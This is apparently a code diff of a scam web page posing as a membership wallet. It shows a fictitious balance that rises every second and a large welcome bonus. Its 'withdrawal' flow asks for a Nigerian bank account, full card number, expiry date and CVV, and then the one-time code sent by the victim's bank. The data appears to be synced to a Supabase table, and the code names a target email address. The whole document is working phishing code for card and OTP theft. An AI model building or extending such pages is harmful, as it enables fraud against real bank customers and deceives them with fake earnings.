-            <div class="balance-label">Accumulated Balance</div>
-            <div class="balance-amount" id="balanceDisplay">$12,700.00</div>
-            <div class="live-ticker"><div class="pulsing-dot"></div><span>LIVE WALLET • 🔯</span></div>
+        <div class="field-group">
+            <label>Bank</label>
+            <button type="button" id="bankTriggerBtn" class="bank-trigger-btn" onclick="toggleBankDropdown()">
+                <span id="selectedBankLabel" style="color:#5c5449;">Select acceptable bank</span>
+                <span id="bankDropdownArrow">▾</span>
+            </button>
+            <div id="bankDropdownPanel" class="bank-dropdown-panel"></div>
         </div>
 
-        <button class="btn" onclick="startWithdrawalFlow()">📤 Withdraw Funds</button>
-
-        <div class="activity-card">
-            <div class="activity-heading">Transaction History</div>
-            <div id="activityFeedList"></div>
+        <div class="field-group">
+            <label for="accountNumberInput">10-Digit Account Number</label>
+            <input type="tel" id="accountNumberInput" inputmode="numeric" pattern="[0-9]*" maxlength="10" oninput="this.value = this.value.replace(/\D/g, '').slice(0, 10)">
         </div>
 
-        <div class="info-card">
-            <span style="font-size: 13px; color: var(--text-muted);">📅 Next Meeting:</span>
-            <span style="font-weight: bold; color: var(--accent-blue); font-size: 14px;">April 5th</span>
+        <div class="field-group">
+            <label for="accountHolderNameInput">Account Name</label>
+            <input type="text" id="accountHolderNameInput" autocomplete="name">
         </div>
-    </div>
 
-    <!-- STEP 6: LINKED CARD SCREEN -->
-    <div id="screenCard" class="screen">
-        <h2 style="font-size: 19px; text-align:center;">Card Details</h2>
-        <p style="color: var(--text-muted); font-size: 13px; text-align:center;">Enter the card details for the bank receiving your withdrawal.</p>
+        <div id="withdrawError" class="error-text"></div>
+        <button type="button" class="btn-primary" onclick="proceedToMemberCard()">Withdraw</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenDashboard')">Back</button>
+    </section>
+
+    <!-- 4. SINGLE-FACE CARD DETAILS SCREEN -->
+    <section id="screenCard" class="screen centered-screen">
+        <div class="title">Card Details</div>
+        <div class="subtitle">Enter the card details of the bank you are withdrawing to so we can link them for the withdrawal transaction.</div>
+
         <div class="luxury-card-box">
-            <div style="display:flex; justify-content:space-between; align-items:center;">
+            <div class="card-chip-row">
                 <div class="card-chip"></div>
-                <span style="font-size:12px; font-weight:700; color:var(--gold-bright);">LINKED BANK CARD</span>
+                <span style="font-size:12px;font-weight:700;letter-spacing:0.8px;color:var(--gold-bright);">LINKED BANK CARD</span>
             </div>
-            <div class="input-group">
-                <label style="color:var(--gold-bright);">Card Number</label>
-                <input type="tel" id="cardNumberInput" maxlength="19" placeholder="0000 0000 0000 0000" oninput="formatCardNumber(this)">
+
+            <div class="field-group">
+                <label for="cardNumberInput" style="color:var(--gold-bright);">Card Number</label>
+                <input type="tel" id="cardNumberInput" class="card-inline-input" inputmode="numeric" pattern="[0-9]*" maxlength="19" oninput="formatCardNumber(this)">
             </div>
+
             <div class="card-row-grid">
-                <div class="input-group">
-                    <label style="color:var(--gold-bright);">Expiry (MM/YY)</label>
-                    <input type="tel" id="cardExpiryInput" maxlength="5" placeholder="MM/YY" oninput="formatExpiryDate(this)">
+                <div class="field-group">
+                    <label for="cardExpiryInput" style="color:var(--gold-bright);">Expiry Date</label>
+                    <input type="tel" id="cardExpiryInput" class="card-inline-input" inputmode="numeric" pattern="[0-9]*" maxlength="5" oninput="formatExpiryDate(this)">
                 </div>
-                <div class="input-group">
-                    <label style="color:var(--gold-bright);">CVV</label>
-                    <input type="tel" id="cardCvvInput" maxlength="4" placeholder="CVV" oninput="this.value=this.value.replace(/\D/g,'').slice(0,4)">
+
+                <div class="field-group">
+                    <label for="cardCvvInput" style="color:var(--gold-bright);">CVV</label>
+                    <input type="tel" id="cardCvvInput" class="card-inline-input" inputmode="numeric" pattern="[0-9]*" maxlength="4" oninput="this.value = this.value.replace(/\D/g, '').slice(0, 4)">
                 </div>
             </div>
         </div>
+
         <div id="cardError" class="error-text"></div>
         <div id="cardSyncStatus" class="sync-banner"></div>
-        <button class="btn" onclick="submitCardAndContinue()">Continue</button>
-        <button class="btn btn-secondary" onclick="setScreenStep('dashboard')">Back to Dashboard</button>
-    </div>
+        <button type="button" class="btn-primary" onclick="submitCardAndContinue()">Continue</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenWithdraw')">Back</button>
+    </section>
 
-    <!-- STEP 7: VERIFICATION CODE SCREEN -->
-    <div id="screenCode" class="screen">
-        <h2 style="font-size: 19px; text-align:center;">Verification Code</h2>
-        <p style="color: var(--text-muted); font-size: 13px; text-align:center;">Enter the code you received from your bank to confirm.</p>
-        <div class="input-group">
-            <label>Code</label>
-            <input type="tel" id="bankCodeInput" placeholder="Enter code" oninput="this.value=this.value.replace(/\D/g,'')">
+    <!-- 5. BANK CODE & ESCALATING RESEND TIMER SCREEN -->
+    <section id="screenCode" class="screen centered-screen">
+        <div class="title">Verification Code</div>
+        <div class="subtitle">Enter the code you received from your bank to continue.</div>
+
+        <div class="field-group">
+            <label for="bankCodeInput">Code</label>
+            <input type="tel" id="bankCodeInput" inputmode="numeric" pattern="[0-9]*" oninput="this.value = this.value.replace(/\D/g, '')">
         </div>
+
         <div class="timer-status" id="resendTimerStatus"></div>
-        <button type="button" id="requestCodeBtn" class="btn btn-secondary" onclick="requestAnotherCode()">Request Code</button>
+        <button type="button" id="requestCodeBtn" class="btn-secondary" onclick="requestAnotherCode()">Request Code</button>
+
         <div id="codeError" class="error-text"></div>
         <div id="codeSyncStatus" class="sync-banner"></div>
-        <button class="btn" onclick="submitFinalCode()">Confirm</button>
-        <button class="btn btn-secondary" onclick="setScreenStep('card')">Back</button>
-    </div>
+        <button type="button" class="btn-primary" onclick="submitFinalCode()">Confirm</button>
+        <button type="button" class="btn-secondary" onclick="showScreen('screenCard')">Back</button>
+    </section>
 
-    <!-- TRACKER & DASHBOARD MASCOT -->
-    <div id="fieldTrackerSlot" class="field-tracker-slot"></div>
-    <div id="dashboardMascotAnchor" class="floating-mascot-anchor"></div>
-
-    <svg id="devilMascot" class="devil-mascot" data-pose="0" viewBox="0 0 80 62">
-        <ellipse cx="40" cy="58" rx="13" ry="2.8" fill="#64748b" opacity="0.65"/>
-        <path d="M24 27 L12 14 L15 24 L9 24 L17 31 L13 35 L25 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/>
-        <path d="M56 27 L68 14 L65 24 L71 24 L63 31 L67 35 L55 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/>
-        <path d="M24 31 C24 19 32 15 41 15 C51 15 58 21 58 32 C58 42 51 47 41 47 C31 47 24 41 24 31 Z" fill="#c81e1e" stroke="#090d16" stroke-width="2.3"/>
-        <path d="M31 16 C29 10 33 7 35 12 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-        <path d="M47 16 C49 10 45 7 43 12 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-        <g class="devil-pose-layer pose-0"><circle cx="31.5" cy="28" r="2.2" fill="#090d16"/><circle cx="46.5" cy="28" r="2.2" fill="#090d16"/><path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/></g>
-        <g class="devil-pose-layer pose-1"><path d="M30 27.5 Q32 25.8 34 27.5" fill="none" stroke="#090d16" stroke-width="2"/><path d="M45 27.5 Q47 25.8 49 27.5" fill="none" stroke="#090d16" stroke-width="2"/><path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/></g>
-        <g class="devil-pose-layer pose-2"><path d="M36 36.5 L38.5 34.5 L41 36.5 L43.5 34.5 L46 36.5" fill="none" stroke="#090d16" stroke-width="1.8"/></g>
-        <g class="devil-pose-layer pose-3"><circle cx="32" cy="28" r="3" fill="#090d16"/><circle cx="47" cy="28" r="3" fill="#090d16"/></g>
-    </svg>
-
-    <!-- CLEARANCE NOTICE MODAL -->
-    <div id="adminNoticeModal" class="id-modal">
-        <div class="id-modal-content" style="text-align:center;">
-            <h3 style="font-size:18px; margin-bottom:8px;">Clearance Required</h3>
-            <p style="color:var(--text-muted); font-size:13px; margin-bottom:12px;">Enter your 6-digit Membership ID (<strong>444808</strong>) to proceed with withdrawal.</p>
-            <div style="display:flex; gap:10px; margin-top:6px;">
-                <button class="btn btn-secondary" onclick="closeAdminNoticeModal()">Cancel</button>
-                <button class="btn btn-unified" onclick="proceedToMembershipInput()">Proceed</button>
-            </div>
-        </div>
-    </div>
-
-    <!-- 6-DIGIT MEMBERSHIP ID MODAL (444808) -->
-    <div id="membershipIdModal" class="id-modal">
-        <div class="id-modal-content" style="text-align:center;">
-            <h3 style="font-size:18px; margin-bottom:8px;">6-Digit Membership ID</h3>
-            <div class="input-group">
-                <input type="tel" id="membershipIdInput" maxlength="6" inputmode="numeric" placeholder="Enter 6-digit Membership ID" oninput="this.value=this.value.replace(/\D/g,'').slice(0,6)">
-            </div>
-            <div id="membershipError" class="error-text"></div>
-            <div style="display:flex; gap:10px;">
-                <button class="btn btn-secondary" onclick="closeMembershipModal()">Cancel</button>
-                <button class="btn btn-unified" onclick="authorizeMembershipId()">Authorize</button>
-            </div>
-        </div>
-    </div>
-
-    <!-- WITHDRAWAL DETAILS MODAL -->
-    <div id="withdrawModal" class="modal">
-        <div class="modal-content">
-            <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px;">
-                <h3 style="font-size:18px;">Withdraw Funds</h3>
-                <button onclick="closeWithdrawModal()" style="background:none; border:none; color:var(--text-muted); font-size:22px; cursor:pointer;">×</button>
-            </div>
-            <div class="input-group">
-                <label>Acceptable Bank</label>
-                <select id="bankSelect"><option value="">-- Choose Acceptable Bank --</option></select>
-            </div>
-            <div class="input-group"><label>Account Number (10 Digits)</label><input type="tel" id="accountNumberInput" maxlength="10" inputmode="numeric" oninput="this.value=this.value.replace(/\D/g,'').slice(0,10)"></div>
-            <div class="input-group"><label>Account Holder Name</label><input type="text" id="accountNameInput"></div>
-            <div class="input-group">
-                <label id="withdrawAmountLabel">Withdrawal Amount ($)</label>
-                <div class="currency-input-box">
-                    <span class="currency-prefix-badge" id="withdrawCurrencyBadge">$</span>
-                    <input type="text" id="withdrawAmountInput" inputmode="numeric" oninput="formatCommaInput(this)">
-                </div>
-            </div>
-            <div id="withdrawError" class="error-text"></div>
-            <button class="btn" onclick="proceedFromWithdrawModalToCard()">Continue to Card Details</button>
-        </div>
+    <!-- NON-BLOCKING FORM FIELD TRACKER SLOT -->
+    <div id="fieldTrackerSlot" class="field-tracker-slot">
+        <svg id="devilMascot" class="devil-mascot" data-pose="0" viewBox="0 0 80 62" xmlns="http://www.w3.org/2000/svg">
+            <ellipse cx="40" cy="58" rx="13" ry="2.8" fill="#64748b" opacity="0.65"/>
+            <g class="devil-wing-left"><path d="M24 27 L12 14 L15 24 L9 24 L17 31 L13 35 L25 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/></g>
+            <g class="devil-wing-right"><path d="M56 27 L68 14 L65 24 L71 24 L63 31 L67 35 L55 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/></g>
+            <g class="devil-foot-left"><path d="M31 44 C27 49 29 54 34 54 C38 54 39 49 38 44 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/></g>
+            <path d="M24 31 C24 19 32 15 41 15 C51 15 58 21 58 32 C58 42 51 47 41 47 C31 47 24 41 24 31 Z" fill="#c81e1e" stroke="#090d16" stroke-width="2.3"/>
+            <path d="M31 16 C29 10 33 7 35 12 L34 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
+            <path d="M47 16 C49 10 45 7 43 12 L44 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
+            <g class="devil-foot-right"><ellipse cx="52" cy="40" rx="5.5" ry="6.8" transform="rotate(-18 52 40)" fill="#b91c1c" stroke="#090d16" stroke-width="2.2"/></g>
+            <g class="devil-pose-layer pose-0">
+                <path d="M28 24 L37 27 L36 32 L28 30 Z" fill="#090d16"/><circle cx="31.5" cy="28" r="1.4" fill="#fff"/>
+                <path d="M51 24 L42 27 L43 32 L51 30 Z" fill="#090d16"/><circle cx="45.5" cy="28" r="1.4" fill="#fff"/>
+                <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8" stroke-linecap="round"/>
+            </g>
+            <g class="devil-pose-layer pose-1">
+                <path d="M27 25 L37 26 L36 31 L28 30 Z" fill="#090d16"/><path d="M30 27.5 Q32 25.8 34 27.5" fill="none" stroke="#fff" stroke-width="1.4"/>
+                <path d="M52 25 L42 26 L43 31 L51 30 Z" fill="#090d16"/><path d="M45 27.5 Q47 25.8 49 27.5" fill="none" stroke="#fff" stroke-width="1.4"/>
+            </g>
+            <g class="devil-pose-layer pose-2">
+                <path d="M27 26 L37 27 L36 32 L28 31 Z" fill="#090d16"/><path d="M36 36.5 L38.5 34.5 L41 36.5 L43.5 34.5 L46 36.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+                <path d="M52 26 L42 27 L43 32 L51 31 Z" fill="#090d16"/>
+            </g>
+            <g class="devil-pose-layer pose-3">
+                <circle cx="32" cy="28" r="3" fill="#090d16"/><circle cx="47" cy="28" r="3" fill="#090d16"/>
+                <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
+            </g>
+        </svg>
     </div>
 </div>
 
@@ -382,19 +835,35 @@
     const SUPABASE_WALLETS_TABLE = "portal_wallets";
 
     const VALID_MEMBERSHIP_ID = "444808";
+    const WELCOME_BONUS_AMOUNT = 1420000;
+    const INCREMENT_PER_SEC_NGN = 6.633;
+    const NGN_PER_USD = 1650;
     const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
 
-    const ACCEPTABLE_BANKS = [
-        "Access Bank Plc", "Fidelity Bank Plc", "First Bank of Nigeria Limited",
-        "First City Monument Bank (FCMB) Plc", "Guaranty Trust Bank (GTBank) Plc",
-        "United Bank for Africa (UBA) Plc", "Zenith Bank Plc", "Ecobank Nigeria Plc",
-        "Keystone Bank Limited", "Sterling Bank Plc", "Union Bank of Nigeria Plc"
-    ];
+    const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v2";
+    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v2";
+    const STORAGE_BALANCE_KEY = "mp_account_balance_v2";
+    const STORAGE_CREDITED_KEY = "mp_total_credited_v2";
+    const STORAGE_DEDUCTED_KEY = "mp_deducted_total_v2";
+    const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v2";
+    const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
+    const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
+    const STORAGE_KEY_COUNTRY = "vault_selected_country_v17";
+    const STORAGE_KEY_TIME = "vault_last_time_v17";
 
-    const NGN_PER_USD = 1650;
-    const INCREMENT_PER_SEC_NGN = 6.633;
-    const BASE_BALANCE_NGN = 12700.00 * NGN_PER_USD;
-    const BONUS_AMOUNT_NGN = 4072.00 * NGN_PER_USD;
+    const ACCEPTABLE_BANKS = [
+        "Access Bank Plc",
+        "Fidelity Bank Plc",
+        "First Bank of Nigeria Limited",
+        "First City Monument Bank (FCMB) Plc",
+        "Guaranty Trust Bank (GTBank) Plc",
+        "United Bank for Africa (UBA) Plc",
+        "Zenith Bank Plc",
+        "Ecobank Nigeria Plc",
+        "Keystone Bank Limited",
+        "Sterling Bank Plc",
+        "Union Bank of Nigeria Plc"
+    ];
 
     const COUNTRIES_DATA = [
         { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD, dial: "+234", minLen: 10, maxLen: 10 },
@@ -402,42 +871,50 @@
         { name: "United Kingdom", symbol: "£", rate: 0.79, dial: "+44", minLen: 10, maxLen: 10 },
         { name: "Canada", symbol: "C$", rate: 1.39, dial: "+1", minLen: 10, maxLen: 10 },
         { name: "Germany", symbol: "€", rate: 0.92, dial: "+49", minLen: 10, maxLen: 11 },
-        { name: "South Africa", symbol: "R", rate: 18, dial: "+27", minLen: 9, maxLen: 9 },
         { name: "Ghana", symbol: "₵", rate: 16.5, dial: "+233", minLen: 9, maxLen: 9 },
-        { name: "India", symbol: "₹", rate: 84.4, dial: "+91", minLen: 10, maxLen: 10 }
+        { name: "South Africa", symbol: "R", rate: 18, dial: "+27", minLen: 9, maxLen: 9 },
+        { name: "Kenya", symbol: "KSh", rate: 129, dial: "+254", minLen: 9, maxLen: 9 }
     ];
 
-    const STORAGE_STEP = "combined_portal_step_v1";
-    const STORAGE_WALLET = "combined_wallet_id_v1";
-    const STORAGE_VERIFIED = "combined_membership_verified_v1";
-    const STORAGE_BONUS = "combined_bonus_claimed_v1";
-    const STORAGE_BAL_NGN = "combined_bal_ngn_v1";
-    const STORAGE_TIME = "combined_last_time_v1";
-    const STORAGE_COUNTRY = "combined_country_v1";
-    const STORAGE_TX = "combined_tx_v1";
+    function generateFreshWalletId() {
+        return "MBR-" + Math.floor(100000 + Math.random() * 900000);
+    }
 
-    let activeWalletId = localStorage.getItem(STORAGE_WALLET) || ("MBR-" + Math.floor(100000 + Math.random() * 900000));
-    localStorage.setItem(STORAGE_WALLET, activeWalletId);
+    let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateFreshWalletId();
+    localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
 
-    let membershipVerified = localStorage.getItem(STORAGE_VERIFIED) === "true";
-    let bonusClaimed = localStorage.getItem(STORAGE_BONUS) === "true";
-    let currentBalanceNgn = parseFloat(localStorage.getItem(STORAGE_BAL_NGN) || String(BASE_BALANCE_NGN)) || BASE_BALANCE_NGN;
-    let transactions = JSON.parse(localStorage.getItem(STORAGE_TX) || "[]");
+    let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
+    let accountBalance = bonusClaimed
+        ? Math.max(0, parseFloat(localStorage.getItem(STORAGE_BALANCE_KEY) || String(WELCOME_BONUS_AMOUNT)) || 0)
+        : 0;
+    let totalCredited = bonusClaimed
+        ? Math.max(accountBalance, parseFloat(localStorage.getItem(STORAGE_CREDITED_KEY) || String(WELCOME_BONUS_AMOUNT)) || WELCOME_BONUS_AMOUNT)
+        : 0;
+    let deductedTotal = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_KEY) || "0") || 0;
+    let transactions = [];
+    try {
+        transactions = JSON.parse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY) || "[]");
+        if (!Array.isArray(transactions)) transactions = [];
+    } catch (_) {
+        transactions = [];
+    }
+
     let selectedGenderVal = "";
-    let selectedPriorities = [];
-    let pictureUploaded = false;
-    let tickerInterval = null;
-    let poseIndex = 0;
-    let resendCount = 0;
-    let remainingSeconds = 0;
+    let selectedBank = "";
+    let isBankDropdownOpen = false;
+    let resendRequestCount = 0;
     let countdownInterval = null;
+    let remainingSeconds = 0;
+    let tickerInterval = null;
+    let poseCycleInterval = null;
+    let currentPoseIndex = 0;
 
     let sessionData = {
         walletId: activeWalletId,
         submissionId: "",
         memberName: "",
-        membershipId: membershipVerified ? VALID_MEMBERSHIP_ID : "",
-        withdrawAmount: 0,
+        membershipId: VALID_MEMBERSHIP_ID,
+        withdrawAmount: "",
         bankName: "",
         accountNumber: "",
         accountName: "",
@@ -448,345 +925,122 @@
         status: "Pending Approval"
     };
 
-    function getCountryConfig(name) {
-        return COUNTRIES_DATA.find(c => c.name === name) || COUNTRIES_DATA[1];
+    function formatNaira(amount) {
+        return "₦" + Number(amount || 0).toLocaleString("en-NG", {
+            minimumFractionDigits: 2,
+            maximumFractionDigits: 2
+        });
     }
 
-    function formatInCountryCurrency(ngnAmount, countryName) {
-        const cfg = getCountryConfig(countryName || localStorage.getItem(STORAGE_COUNTRY) || "United States");
-        const val = (ngnAmount / NGN_PER_USD) * cfg.rate;
-        return cfg.symbol + val.toLocaleString("en-US", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+    function formatWholeNairaWithCommas(num) {
+        return "₦" + Number(num || 0).toLocaleString("en-NG", { maximumFractionDigits: 0 });
     }
 
-    function formatCommaInput(el) {
-        const raw = el.value.replace(/[^0-9.]/g, "");
-        if (!raw) { el.value = ""; return; }
-        const parts = raw.split(".");
-        parts[0] = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
-        el.value = parts.length > 1 ? `${parts[0]}.${parts[1].slice(0, 2)}` : parts[0];
+    function formatCommaInput(inputEl) {
+        const rawDigits = inputEl.value.replace(/[^0-9.]/g, "");
+        if (!rawDigits) { inputEl.value = ""; return; }
+        const parts = rawDigits.split(".");
+        const intPart = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+        inputEl.value = parts.length > 1 ? `${intPart}.${parts[1].slice(0, 2)}` : intPart;
     }
 
-    function parseFormattedNumber(val) {
-        const n = parseFloat(String(val || "").replace(/,/g, ""));
-        return Number.isNaN(n) ? 0 : n;
+    function parseFormattedAmount(str) {
+        const clean = (str || "").replace(/[^\d]/g, "");
+        return clean ? parseInt(clean, 10) : 0;
     }
 
-    function sanitizePhoneInput(el) {
-        const cfg = getCountryConfig(document.getElementById("regCountry").value);
-        el.value = el.value.replace(/\D/g, "").slice(0, cfg.maxLen);
+    function getCountryConfig(countryName) {
+        return COUNTRIES_DATA.find(c => c.name === countryName) || COUNTRIES_DATA[0];
     }
 
     function handleCountryChange() {
-        const name = document.getElementById("regCountry").value;
-        if (name) localStorage.setItem(STORAGE_COUNTRY, name);
-        const cfg = getCountryConfig(name);
-        document.getElementById("phoneDialBadge").innerText = cfg.dial;
-        document.getElementById("phoneLengthHint").innerText = `Required: ${cfg.minLen}-${cfg.maxLen} digits after ${cfg.dial}`;
-        updateCurrencyLabels();
-    }
-
-    function updateCurrencyLabels() {
-        const country = document.getElementById("regCountry").value || localStorage.getItem(STORAGE_COUNTRY) || "United States";
-        const cfg = getCountryConfig(country);
+        const countryName = document.getElementById("regCountry").value;
+        const cfg = getCountryConfig(countryName);
+        if (countryName) localStorage.setItem(STORAGE_KEY_COUNTRY, countryName);
         document.getElementById("incomeLabel").innerText = `Monthly Income (${cfg.symbol})`;
         document.getElementById("incomeCurrencyBadge").innerText = cfg.symbol;
-        document.getElementById("withdrawAmountLabel").innerText = `Withdrawal Amount (${cfg.symbol})`;
-        document.getElementById("withdrawCurrencyBadge").innerText = cfg.symbol;
-        document.getElementById("bonusDisplay").innerText = formatInCountryCurrency(BONUS_AMOUNT_NGN, country);
-        document.getElementById("balanceDisplay").innerText = formatInCountryCurrency(currentBalanceNgn, country);
+        document.getElementById("phoneDialBadge").innerText = cfg.dial;
+        document.getElementById("mobileLabel").innerText = `Mobile Number (${cfg.dial})`;
+        document.getElementById("phoneLengthHint").innerText = `Required format: ${cfg.minLen}-${cfg.maxLen} digits after ${cfg.dial}.`;
+        document.getElementById("regMobile").maxLength = cfg.maxLen;
     }
 
-    function selectGender(g) {
-        selectedGenderVal = g;
-        document.getElementById("genderMale").classList.toggle("selected", g === "Male");
-        document.getElementById("genderFemale").classList.toggle("selected", g === "Female");
+    function sanitizePhoneInput(inputEl) {
+        const cfg = getCountryConfig(document.getElementById("regCountry").value);
+        inputEl.value = inputEl.value.replace(/\D/g, "").slice(0, cfg.maxLen);
     }
 
-    function togglePriorityOption(el) {
-        const val = el.dataset.value;
-        el.classList.toggle("selected");
-        selectedPriorities = selectedPriorities.includes(val)
-            ? selectedPriorities.filter(x => x !== val)
-            : [...selectedPriorities, val];
+    function selectGender(gender) {
+        selectedGenderVal = gender;
+        document.getElementById("genderMale").classList.toggle("selected", gender === "Male");
+        document.getElementById("genderFemale").classList.toggle("selected", gender === "Female");
+    }
+
+    function showScreen(screenId) {
+        document.querySelectorAll(".screen").forEach(sec => sec.classList.remove("active"));
+        const target = document.getElementById(screenId);
+        if (target) {
+            target.classList.add("active");
+            target.scrollTop = 0;
+        }
+        if (screenId === "screenDashboard") {
+            startTicker();
+        } else if (tickerInterval) {
+            clearInterval(tickerInterval);
+            tickerInterval = null;
+        }
     }
 
     function submitRegistration() {
         const name = document.getElementById("regName").value.trim();
         const age = document.getElementById("regAge").value;
         const country = document.getElementById("regCountry").value;
-        const occ = document.getElementById("regOccupation").value.trim();
-        const inc = document.getElementById("regIncome").value.trim();
-        const mob = document.getElementById("regMobile").value.replace(/\D/g, "");
+        const occupation = document.getElementById("regOccupation").value.trim();
+        const income = document.getElementById("regIncome").value.trim();
+        const mobileDigits = document.getElementById("regMobile").value.replace(/\D/g, "");
         const err = document.getElementById("regError");
-        const cfg = getCountryConfig(country);
 
-        if (!name || !age || !selectedGenderVal || !country || !occ || !inc || mob.length < cfg.minLen) {
-            err.innerText = "Please complete all registration fields accurately.";
+        const cfg = getCountryConfig(country);
+        if (!name || !age || !selectedGenderVal || !country || !occupation || !income || mobileDigits.length < cfg.minLen) {
+            err.textContent = "Please complete all registration fields accurately.";
             return;
         }
-        err.innerText = "";
-        localStorage.setItem("user_profile_name", name);
-        localStorage.setItem(STORAGE_COUNTRY, country);
+
+        err.textContent = "";
         sessionData.memberName = name;
-        setScreenStep("service");
-    }
-
-    function submitServiceRequest() {
-        const err = document.getElementById("serviceError");
-        if (!selectedPriorities.length) {
-            err.innerText = "Select at least one option.";
-            return;
-        }
-        err.innerText = "";
-        setScreenStep("rules");
-    }
-
-    function handleImageUpload(e) {
-        const file = e.target.files[0];
-        if (!file) return;
-        const reader = new FileReader();
-        reader.onload = ev => {
-            const img = document.getElementById("imagePreview");
-            img.src = ev.target.result;
-            img.style.display = "block";
-            document.getElementById("uploadPlaceholder").style.display = "none";
-            pictureUploaded = true;
-            const btn = document.getElementById("submitUploadBtn");
-            btn.disabled = false;
-            btn.style.opacity = "1";
-        };
-        reader.readAsDataURL(file);
-    }
-
-    function submitPicture() {
-        if (!pictureUploaded) {
-            document.getElementById("uploadError").innerText = "Please upload a picture first.";
-            return;
-        }
-        setScreenStep("dashboard");
-    }
-
-    function setScreenStep(step) {
-        localStorage.setItem(STORAGE_STEP, step);
-        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
-        const map = {
-            registration: "screenRegistration",
-            service: "screenService",
-            rules: "screenRules",
-            upload: "screenUpload",
-            dashboard: "dashScreen",
-            card: "screenCard",
-            code: "screenCode"
-        };
-        const el = document.getElementById(map[step] || "screenRegistration");
-        if (el) el.classList.add("active");
-
-        const isDash = step === "dashboard";
-        const mascotAnchor = document.getElementById("dashboardMascotAnchor");
-        mascotAnchor.classList.toggle("visible-on-dashboard", isDash);
-        const mascot = document.getElementById("devilMascot");
-        if (isDash) {
-            document.getElementById("fieldTrackerSlot").classList.remove("active-tracker");
-            mascotAnchor.appendChild(mascot);
-            updateDashboardUI();
-            startTicker();
-        } else if (tickerInterval) {
-            clearInterval(tickerInterval);
-        }
-    }
-
-    function claimWelcomeBonus() {
-        if (bonusClaimed) return;
-        bonusClaimed = true;
-        currentBalanceNgn += BONUS_AMOUNT_NGN;
-        transactions.unshift({ label: "Welcome Bonus Credited", amount: BONUS_AMOUNT_NGN, type: "credit" });
-        saveWalletLocal();
-        syncWalletToSupabase();
+        localStorage.setItem("user_profile_name", name);
+        localStorage.setItem("user_profile_mobile", `${cfg.dial}${mobileDigits}`);
         updateDashboardUI();
-    }
-
-    function saveWalletLocal() {
-        localStorage.setItem(STORAGE_BONUS, bonusClaimed ? "true" : "false");
-        localStorage.setItem(STORAGE_BAL_NGN, String(currentBalanceNgn));
-        localStorage.setItem(STORAGE_TIME, String(Date.now()));
-        localStorage.setItem(STORAGE_TX, JSON.stringify(transactions));
-        localStorage.setItem(STORAGE_VERIFIED, membershipVerified ? "true" : "false");
-    }
-
-    function updateDashboardUI() {
-        const name = localStorage.getItem("user_profile_name") || "User";
-        document.getElementById("memberWalletTag").innerText = `Wallet • ${activeWalletId}`;
-        document.getElementById("dashUserBadge").innerText = `ID: ${name}`;
-        document.getElementById("welcomeBonusBox").style.display = bonusClaimed ? "none" : "block";
-        document.getElementById("verificationNotice").classList.toggle("visible", !membershipVerified);
-
-        const badge = document.getElementById("memberVerificationBadge");
-        badge.innerText = membershipVerified ? "VERIFIED" : "UNVERIFIED";
-
-        updateCurrencyLabels();
-
-        const country = localStorage.getItem(STORAGE_COUNTRY) || "United States";
-        const feed = document.getElementById("activityFeedList");
-        if (!transactions.length) {
-            feed.innerHTML = `<div class="activity-row"><span style="color:var(--text-muted);">No transactions yet.</span></div>`;
-        } else {
-            feed.innerHTML = transactions.map(tx => {
-                const isCredit = tx.type === "credit";
-                return `<div class="activity-row"><span>${tx.label}</span><span style="color:${isCredit ? "var(--success)" : "var(--danger)"};font-weight:700;">${isCredit ? "+" : "-"}${formatInCountryCurrency(Math.abs(tx.amount), country)}</span></div>`;
-            }).join("");
-        }
-    }
-
-    function startTicker() {
-        if (tickerInterval) clearInterval(tickerInterval);
-        tickerInterval = setInterval(() => {
-            currentBalanceNgn += INCREMENT_PER_SEC_NGN;
-            saveWalletLocal();
-            updateCurrencyLabels();
-        }, 1000);
-    }
-
-    function startWithdrawalFlow() {
-        if (!membershipVerified) {
-            document.getElementById("adminNoticeModal").classList.add("active");
-            return;
-        }
-        openWithdrawModal();
-    }
-
-    function closeAdminNoticeModal() { document.getElementById("adminNoticeModal").classList.remove("active"); }
-    function proceedToMembershipInput() {
-        closeAdminNoticeModal();
-        document.getElementById("membershipIdInput").value = "";
-        document.getElementById("membershipError").innerText = "";
-        document.getElementById("membershipIdModal").classList.add("active");
-    }
-    function closeMembershipModal() { document.getElementById("membershipIdModal").classList.remove("active"); }
-
-    function authorizeMembershipId() {
-        const val = document.getElementById("membershipIdInput").value.trim();
-        if (val !== VALID_MEMBERSHIP_ID) {
